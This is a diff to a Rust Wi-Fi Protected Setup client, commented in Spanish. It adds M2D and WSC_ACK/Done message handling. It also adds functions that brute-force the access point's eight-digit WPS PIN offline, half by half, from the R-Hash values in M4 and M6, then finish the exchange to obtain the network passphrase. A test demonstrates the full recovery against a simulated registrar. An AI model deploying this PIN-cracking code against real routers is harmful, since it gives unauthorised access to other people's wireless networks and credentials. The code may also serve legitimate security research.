@@ -26,6 +26,9 @@ pub const MSG_M5: u8 = 0x09;
 pub const MSG_M6: u8 = 0x0a;
 pub const MSG_M7: u8 = 0x0b;
 pub const MSG_M8: u8 = 0x0c;
+pub const MSG_WSC_ACK: u8 = 0x0d;
+pub const MSG_WSC_NACK: u8 = 0x0e;
+pub const MSG_WSC_DONE: u8 = 0x0f;
 
 // ── Config Error (atributo 0x1009) ──────────────────────────────────────────
 pub const CFG_NO_ERROR: u16 = 0;
@@ -258,6 +261,71 @@ pub fn build_eap_wfa(code: u8, id: u8, opcode: u8, payload: &[u8]) -> Vec<u8> {
     e.push(0); // Flags (sin fragmentacion)
     e.extend_from_slice(payload);
     e
+}
+
+// ── Control WSC (WSC_ACK / WSC_Done) y M2D ──────────────────────────────────
+
+/// Mensaje de control WSC (hostap `wps_build_wsc_ack`/`wps_build_wsc_done`):
+/// Version, Message Type (0x0d ACK / 0x0f Done), Enrollee Nonce, Registrar
+/// Nonce y WFA VendorExt Version2=2.0.
+fn wps_build_control(msg_type: u8, enrollee_nonce: &[u8; 16], registrar_nonce: &[u8; 16]) -> Vec<u8> {
+    let mut m = Vec::with_capacity(64);
+    m.extend_from_slice(&wps_attr(TAG_VERSION, &[0x10]));
+    m.extend_from_slice(&wps_attr(TAG_MSG_TYPE, &[msg_type]));
+    m.extend_from_slice(&wps_attr(TAG_ENROLLEE_NONCE, enrollee_nonce));
+    m.extend_from_slice(&wps_attr(TAG_REGISTRAR_NONCE, registrar_nonce));
+    m.extend_from_slice(&wps_attr(0x1049, &[0x00, 0x37, 0x2A, 0x00, 0x01, 0x20]));
+    m
+}
+
+/// WSC_ACK del enrollee como respuesta a M2D. Devuelve los nonces que trajo
+/// M2D (enrollee propio + registrar del AP).
+pub fn wps_build_wsc_ack(enrollee_nonce: &[u8; 16], registrar_nonce: &[u8; 16]) -> Vec<u8> {
+    wps_build_control(MSG_WSC_ACK, enrollee_nonce, registrar_nonce)
+}
+
+/// WSC_Done del enrollee tras procesar M8 (hostap `wps_build_wsc_done`).
+pub fn wps_build_wsc_done(enrollee_nonce: &[u8; 16], registrar_nonce: &[u8; 16]) -> Vec<u8> {
+    wps_build_control(MSG_WSC_DONE, enrollee_nonce, registrar_nonce)
+}
+
+/// M2D recibido del AP: nonces para responder WSC_ACK y ConfigError.
+#[derive(Debug, Clone, PartialEq, Eq)]
+pub struct M2dInfo {
+    pub enrollee_nonce: [u8; 16],
+    pub registrar_nonce: [u8; 16],
+    pub config_error: u16,
+}
+
+/// Parsea un M2D (payload de EAP-Expanded WSC_MSG). Valida Message Type=M2D
+/// y extrae Enrollee Nonce, Registrar Nonce (16 B) y ConfigError. M2D no es
+/// un rechazo del PIN: indica que el registrador no tiene device password
+/// disponible para este enrollee; el enrollee responde WSC_ACK y sigue a la
+/// espera de M2 (hostap `wps_enrollee_get_msg` case RECEIVED_M2D).
+pub fn parse_m2d(payload: &[u8]) -> Result<M2dInfo, WpsError> {
+    let tlvs = wps_parse_tlvs(payload);
+    let mt = wps_attr_get(&tlvs, TAG_MSG_TYPE).and_then(|v| v.first().copied()).unwrap_or(0);
+    if mt != MSG_M2D {
+        return Err(WpsError::BadMsgType(mt));
+    }
+    let en = wps_attr_get(&tlvs, TAG_ENROLLEE_NONCE).ok_or(WpsError::MissingAttr(TAG_ENROLLEE_NONCE))?;
+    if en.len() != 16 {
+        return Err(WpsError::BadAttrLen(TAG_ENROLLEE_NONCE));
+    }
+    let rn = wps_attr_get(&tlvs, TAG_REGISTRAR_NONCE).ok_or(WpsError::MissingAttr(TAG_REGISTRAR_NONCE))?;
+    if rn.len() != 16 {
+        return Err(WpsError::BadAttrLen(TAG_REGISTRAR_NONCE));
+    }
+    let config_error = match wps_attr_get(&tlvs, TAG_CONFIG_ERROR) {
+        Some(c) if c.len() >= 2 => u16::from_be_bytes([c[0], c[1]]),
+        Some(_) => return Err(WpsError::BadAttrLen(TAG_CONFIG_ERROR)),
+        None => 0,
+    };
+    let mut enrollee_nonce = [0u8; 16];
+    enrollee_nonce.copy_from_slice(en);
+    let mut registrar_nonce = [0u8; 16];
+    registrar_nonce.copy_from_slice(rn);
+    Ok(M2dInfo { enrollee_nonce, registrar_nonce, config_error })
 }
 
 // ── Derivación de claves (hostap wps_derive_keys / wps_derive_psk) ──────────
@@ -660,6 +728,8 @@ pub struct EnrolleeSession {
     pub nonce_r: [u8; 16],
     pub pub_r: [u8; 192],
     r_hash2_saved: [u8; 32],
+    /// Primera mitad recuperada offline de R-Hash1 (para el checksum de la 2ª).
+    p1_found: Option<u16>,
 }
 
 impl EnrolleeSession {
@@ -679,6 +749,7 @@ impl EnrolleeSession {
             nonce_r: [0; 16],
             pub_r: [0; 192],
             r_hash2_saved: [0; 32],
+            p1_found: None,
         }
     }
 
@@ -869,6 +940,84 @@ impl EnrolleeSession {
         let plain = self.decrypt_and_verify_kwa(&tlvs)?;
         let cred_bytes = wps_attr_get(&plain, TAG_CRED).ok_or(WpsError::MissingAttr(TAG_CRED))?;
         parse_credential(cred_bytes).ok_or(WpsError::BadCredential)
+    }
+
+    /// Recupera offline la primera mitad del PIN desde el M4 (R-Hash1) sin
+    /// conocer el PIN (ataque de Viehböck): prueba las 10.000 mitades de 4
+    /// dígitos. Las claves DH/AuthKey no dependen del PIN, así que la sesión
+    /// queda lista para enviar M5 con `build_m5`.
+    pub fn brute_first_half(&mut self, payload: &[u8], prev_m3: &[u8]) -> Result<u16, WpsError> {
+        let tlvs = wps_parse_tlvs(payload);
+        Self::check_type_cfg(&tlvs, MSG_M4, true)?;
+        self.verify_auth(prev_m3, payload)?;
+        let r_hash1 = wps_attr_get(&tlvs, TAG_R_HASH1).ok_or(WpsError::MissingAttr(TAG_R_HASH1))?;
+        let r_hash2 = wps_attr_get(&tlvs, TAG_R_HASH2).ok_or(WpsError::MissingAttr(TAG_R_HASH2))?;
+        if r_hash1.len() != 32 || r_hash2.len() != 32 {
+            return Err(WpsError::BadAttrLen(TAG_R_HASH1));
+        }
+        self.r_hash2_saved.copy_from_slice(r_hash2);
+        let plain = self.decrypt_and_verify_kwa(&tlvs)?;
+        let rs1 = wps_attr_get(&plain, TAG_R_SNONCE1).ok_or(WpsError::MissingAttr(TAG_R_SNONCE1))?;
+        if rs1.len() != 16 {
+            return Err(WpsError::BadAttrLen(TAG_R_SNONCE1));
+        }
+        let authkey = self.keys()?.authkey;
+        for p1 in 0u16..10000 {
+            let half = format!("{p1:04}");
+            let psk1 = psk_from_pixie_half(&authkey, half.as_bytes());
+            let expect = hmac_sha256(&authkey, &[rs1, &psk1, &self.pub_e, &self.pub_r]);
+            if expect.as_slice() == r_hash1 {
+                self.psk1 = psk1;
+                self.p1_found = Some(p1);
+                return Ok(p1);
+            }
+        }
+        Err(WpsError::FirstHalfMismatch)
+    }
+
+    /// Recupera offline la segunda mitad del PIN desde R-Hash2 (M4) y R-S2
+    /// (M6). Con P1 conocida respeta el checksum estándar (000-999); si no,
+    /// cae a 4 dígitos. Deja la sesión lista para enviar M7 con `build_m7`.
+    pub fn brute_second_half(&mut self, payload: &[u8], prev_m5: &[u8]) -> Result<[u8; 4], WpsError> {
+        let tlvs = wps_parse_tlvs(payload);
+        Self::check_type_cfg(&tlvs, MSG_M6, false)?;
+        self.verify_auth(prev_m5, payload)?;
+        let plain = self.decrypt_and_verify_kwa(&tlvs)?;
+        let rs2 = wps_attr_get(&plain, TAG_R_SNONCE2).ok_or(WpsError::MissingAttr(TAG_R_SNONCE2))?;
+        if rs2.len() != 16 {
+            return Err(WpsError::BadAttrLen(TAG_R_SNONCE2));
+        }
+        let authkey = self.keys()?.authkey;
+        let rh2 = self.r_hash2_saved;
+        let pke = self.pub_e;
+        let pkr = self.pub_r;
+        let check = |half: &[u8]| -> Option<[u8; 16]> {
+            let psk2 = psk_from_pixie_half(&authkey, half);
+            let expect = hmac_sha256(&authkey, &[rs2, &psk2, &pke, &pkr]);
+            if expect == rh2 { Some(psk2) } else { None }
+        };
+        if let Some(p1) = self.p1_found {
+            for p2 in 0u16..1000 {
+                let c = wps_pin_checksum(p1 as u32 * 1000 + p2 as u32);
+                let s = format!("{p2:03}{c}");
+                if let Some(psk2) = check(s.as_bytes()) {
+                    self.psk2 = psk2;
+                    let mut out = [0u8; 4];
+                    out.copy_from_slice(s.as_bytes());
+                    return Ok(out);
+                }
+            }
+        }
+        for p2 in 0u16..10000 {
+            let s = format!("{p2:04}");
+            if let Some(psk2) = check(s.as_bytes()) {
+                self.psk2 = psk2;
+                let mut out = [0u8; 4];
+                out.copy_from_slice(s.as_bytes());
+                return Ok(out);
+            }
+        }
+        Err(WpsError::SecondHalfMismatch)
     }
 }
 
@@ -1609,6 +1758,77 @@ mod tests {
         assert_eq!(wps_pin_checksum(9999999), 5, "checksum de 9999999");
     }
 
+    #[test]
+    fn m2d_parse_and_wsc_ack_message() {
+        let en = [0x11u8; 16];
+        let rn = [0x22u8; 16];
+        let mut m2d = Vec::new();
+        m2d.extend_from_slice(&wps_attr(TAG_VERSION, &[0x10]));
+        m2d.extend_from_slice(&wps_attr(TAG_MSG_TYPE, &[MSG_M2D]));
+        m2d.extend_from_slice(&wps_attr(TAG_ENROLLEE_NONCE, &en));
+        m2d.extend_from_slice(&wps_attr(TAG_REGISTRAR_NONCE, &rn));
+        m2d.extend_from_slice(&wps_attr(TAG_CONFIG_ERROR, &0u16.to_be_bytes()));
+        let info = parse_m2d(&m2d).expect("M2D valido");
+        assert_eq!(info.enrollee_nonce, en);
+        assert_eq!(info.registrar_nonce, rn);
+        assert_eq!(info.config_error, 0);
+
+        let ack = wps_build_wsc_ack(&info.enrollee_nonce, &info.registrar_nonce);
+        let tlvs = wps_parse_tlvs(&ack);
+        assert_eq!(wps_attr_get(&tlvs, TAG_VERSION), Some(&[0x10u8][..]));
+        assert_eq!(wps_attr_get(&tlvs, TAG_MSG_TYPE), Some(&[MSG_WSC_ACK][..]));
+        assert_eq!(wps_attr_get(&tlvs, TAG_ENROLLEE_NONCE), Some(&en[..]));
+        assert_eq!(wps_attr_get(&tlvs, TAG_REGISTRAR_NONCE), Some(&rn[..]));
+        assert_eq!(
+            wps_attr_get(&tlvs, 0x1049),
+            Some(&[0x00, 0x37, 0x2A, 0x00, 0x01, 0x20][..])
+        );
+
+        let done = wps_build_wsc_done(&en, &rn);
+        let dt = wps_parse_tlvs(&done);
+        assert_eq!(wps_attr_get(&dt, TAG_MSG_TYPE), Some(&[MSG_WSC_DONE][..]));
+        assert_eq!(wps_attr_get(&dt, TAG_ENROLLEE_NONCE), Some(&en[..]));
+        assert_eq!(wps_attr_get(&dt, TAG_REGISTRAR_NONCE), Some(&rn[..]));
+
+        let mut not_m2d = Vec::new();
+        not_m2d.extend_from_slice(&wps_attr(TAG_MSG_TYPE, &[MSG_M2]));
+        assert_eq!(parse_m2d(&not_m2d), Err(WpsError::BadMsgType(MSG_M2)));
+        assert_eq!(parse_m2d(&[]), Err(WpsError::BadMsgType(0)));
+    }
+
+    #[test]
+    fn m2d_ack_then_m2_still_completes_flow() {
+        let mac_e = [0x02, 0x11, 0x22, 0x33, 0x44, 0x55];
+        let mut session = EnrolleeSession::new(mac_e, [0xAA; 16], [0x11; 16], BigUint::from(424243u32));
+        let reg = registrar_with_pin(*b"12345670");
+        let m1 = session.build_m1();
+        let mut m2d = Vec::new();
+        m2d.extend_from_slice(&wps_attr(TAG_VERSION, &[0x10]));
+        m2d.extend_from_slice(&wps_attr(TAG_MSG_TYPE, &[MSG_M2D]));
+        m2d.extend_from_slice(&wps_attr(TAG_ENROLLEE_NONCE, &session.nonce_e));
+        m2d.extend_from_slice(&wps_attr(TAG_REGISTRAR_NONCE, &reg.nonce_r));
+        m2d.extend_from_slice(&wps_attr(TAG_CONFIG_ERROR, &0u16.to_be_bytes()));
+        let info = parse_m2d(&m2d).expect("M2D valido");
+        let ack = wps_build_wsc_ack(&info.enrollee_nonce, &info.registrar_nonce);
+        assert_eq!(
+            wps_attr_get(&wps_parse_tlvs(&ack), TAG_REGISTRAR_NONCE),
+            Some(&reg.nonce_r[..])
+        );
+        // Tras contestar el M2D con WSC_ACK, un M2 ordinario completa M1-M8.
+        let m2 = reg.build_m2(&session, &m1);
+        session.process_m2(&m2, &m1, b"12345670").unwrap();
+        let m3 = session.build_m3(&m2, [0x66; 16], [0x77; 16]).unwrap();
+        let m4 = reg.build_m4(&session, &m3);
+        session.process_m4(&m4, &m3).unwrap();
+        let m5 = session.build_m5(&m4, &[0x88; 16]).unwrap();
+        let m6 = reg.build_m6(&session, &m5);
+        session.process_m6(&m6, &m5).unwrap();
+        let m7 = session.build_m7(&m6, &[0x99; 16]).unwrap();
+        let m8 = reg.build_m8(&session, &m7);
+        let cred = session.process_m8(&m8, &m7).unwrap();
+        assert_eq!(cred.psk, b"test-pass-123");
+    }
+
     // ── Registrador sintético (lado AP) para el flujo completo ──────────────
     struct FakeRegistrar {
         mac_r: [u8; 6],
@@ -1810,6 +2030,57 @@ mod tests {
         let got = e.process_m8(&m8, &m7).expect("M8 enrollee");
         assert_eq!(got.psk, b"test-pass-123");
         assert_eq!(got.ssid, "La Fory 3H");
+    }
+
+    #[test]
+    fn brute_force_recovers_pin_from_m4_m6() {
+        // El AP (registrador) conoce el PIN real; el enrollee arranca con uno
+        // falso. R-Hash1/2 del M4/M6 permiten recuperar P1/P2 offline y
+        // completar M7/M8 hasta la PSK real.
+        let pin = *b"12345670";
+        let wrong = *b"00000000";
+        let mut e = EnrolleeSession::new(
+            [0x02, 0x11, 0x22, 0x33, 0x44, 0x55],
+            [0xAA; 16],
+            [0x11; 16],
+            BigUint::from(424243u32),
+        );
+        let mut r = RegistrarSession::new(
+            [0xD8, 0xA7, 0x56, 0x31, 0xBF, 0x13],
+            [0xBB; 16],
+            [0x22; 16],
+            BigUint::from(987654u32),
+            &pin,
+        );
+        let m1 = e.build_m1();
+        r.process_m1(&m1).expect("M1 registrador");
+        let m2 = r.build_m2(&m1).expect("M2 registrador");
+        e.process_m2(&m2, &m1, &wrong).expect("M2 enrollee");
+        let m3 = e.build_m3(&m2, [0x66; 16], [0x77; 16]).expect("M3 enrollee");
+        r.process_m3(&m3, &m2).expect("M3 registrador");
+        let m4 = r.build_m4(&m3, [0x67; 16], [0x78; 16], &[0x55; 16]).expect("M4 registrador");
+        assert_eq!(e.process_m4(&m4, &m3).unwrap_err(), WpsError::FirstHalfMismatch);
+        let p1 = e.brute_first_half(&m4, &m3).expect("P1 offline desde R-Hash1");
+        assert_eq!(p1, 1234);
+        let m5 = e.build_m5(&m4, &[0x88; 16]).expect("M5 enrollee");
+        r.process_m5(&m5, &m4).expect("M5 registrador");
+        let m6 = r.build_m6(&m5, [0x78; 16], &[0x66; 16]).expect("M6 registrador");
+        assert_eq!(e.process_m6(&m6, &m5).unwrap_err(), WpsError::SecondHalfMismatch);
+        let p2 = e.brute_second_half(&m6, &m5).expect("P2 offline desde R-Hash2");
+        assert_eq!(&p2, b"5670");
+        let m7 = e.build_m7(&m6, &[0x99; 16]).expect("M7 enrollee");
+        r.process_m7(&m7, &m6).expect("M7 registrador");
+        let mut cred = Vec::new();
+        cred.extend_from_slice(&wps_attr(TAG_NETWORK_INDEX, &[1]));
+        cred.extend_from_slice(&wps_attr(TAG_SSID, b"La Fory 3H"));
+        cred.extend_from_slice(&wps_attr(TAG_AUTH_TYPE, &0x0020u16.to_be_bytes()));
+        cred.extend_from_slice(&wps_attr(TAG_ENCR_TYPE, &0x0008u16.to_be_bytes()));
+        cred.extend_from_slice(&wps_attr(TAG_NETWORK_KEY_INDEX, &[1]));
+        cred.extend_from_slice(&wps_attr(TAG_NETWORK_KEY, b"test-pass-123"));
+        cred.extend_from_slice(&wps_attr(TAG_MAC_ADDR, &r.mac_r));
+        let m8 = r.build_m8(&m7, &cred, &[0xAA; 16]).expect("M8 registrador");
+        let got = e.process_m8(&m8, &m7).expect("M8 enrollee");
+        assert_eq!(got.psk, b"test-pass-123");
     }
 
     #[test]
